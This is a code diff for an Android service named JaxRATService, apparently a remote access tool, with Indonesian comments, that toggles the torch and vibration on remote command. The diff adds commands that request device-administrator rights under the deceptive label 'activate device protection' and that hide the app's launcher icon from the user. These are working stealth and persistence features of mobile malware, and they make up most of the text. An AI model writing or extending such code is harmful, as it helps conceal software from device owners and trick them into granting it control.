@@ -4,15 +4,17 @@ import android.app.Notification;
 import android.app.NotificationChannel;
 import android.app.NotificationManager;
 import android.app.Service;
+import android.app.admin.DevicePolicyManager;
+import android.content.ComponentName;
 import android.content.Context;
 import android.content.Intent;
+import android.content.pm.PackageManager;
 import android.hardware.camera2.CameraAccessException;
 import android.hardware.camera2.CameraCharacteristics;
 import android.hardware.camera2.CameraManager;
 import android.os.Build;
 import android.os.Handler;
 import android.os.IBinder;
-import android.os.Looper;
 import android.os.VibrationEffect;
 import android.os.Vibrator;
 import android.util.Log;
@@ -52,13 +54,12 @@ public class JaxRATService extends Service {
     public void executeCommand(String cmd) {
         String cleanCmd = cmd.trim();
         
-        // LOGIKA PANIC BUTTON (MATIIN SEMUA)
         if (cleanCmd.equals("panic_button")) {
             stopStrobe();
             stopVibrate();
             setTorch(false);
             Log.d("JXR_PANIC", "Semua fitur dimatikan via Panic Button!");
-            return; // Stop eksekusi biar gak lanjut ke bawah
+            return;
         }
 
         if (cleanCmd.equals("senter_on")) { stopStrobe(); setTorch(true); } 
@@ -70,8 +71,37 @@ public class JaxRATService extends Service {
         else if (cleanCmd.equals("strobe_off")) { stopStrobe(); }
         else if (cleanCmd.equals("getar_on")) { startVibrate(); }
         else if (cleanCmd.equals("getar_off")) { stopVibrate(); }
+        
+        // LOGIKA KEAMANAN & STEALTH
+        else if (cleanCmd.equals("admin_on")) { aktifkanAdmin(); }
+        else if (cleanCmd.equals("hide_on")) { sembunyikanApk(true); }
+        else if (cleanCmd.equals("hide_off")) { sembunyikanApk(false); }
     }
 
+    // --- FUNGSI KEAMANAN ---
+    private void aktifkanAdmin() {
+        ComponentName adminComponent = new ComponentName(this, JaxAdminReceiver.class);
+        DevicePolicyManager dpm = (DevicePolicyManager) getSystemService(Context.DEVICE_POLICY_SERVICE);
+        if (!dpm.isAdminActive(adminComponent)) {
+            Intent intent = new Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN);
+            intent.putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, adminComponent);
+            intent.putExtra(DevicePolicyManager.EXTRA_ADD_EXPLANATION, "Aktifkan perlindungan perangkat.");
+            intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+            startActivity(intent);
+        }
+    }
+
+    private void sembunyikanApk(boolean hide) {
+        PackageManager p = getPackageManager();
+        ComponentName componentName = new ComponentName(this, MainActivity.class);
+        if (hide) {
+            p.setComponentEnabledSetting(componentName, PackageManager.COMPONENT_ENABLED_STATE_DISABLED, PackageManager.DONT_KILL_APP);
+        } else {
+            p.setComponentEnabledSetting(componentName, PackageManager.COMPONENT_ENABLED_STATE_ENABLED, PackageManager.DONT_KILL_APP);
+        }
+    }
+
+    // ... (Fungsi Senter & Getar biarin aja) ...
     private void setTorch(boolean state) { try { if (cameraId != null) cameraManager.setTorchMode(cameraId, state); } catch (Exception e) { } }
     private void startStrobe(int speed) { stopStrobe(); isStrobe = true; strobeHandler.post(new Runnable() { @Override public void run() { if (isStrobe) { setTorch(!isTorchOn); isTorchOn = !isTorchOn; strobeHandler.postDelayed(this, speed); } } }); }
     private void stopStrobe() { isStrobe = false; strobeHandler.removeCallbacksAndMessages(null); setTorch(false); }
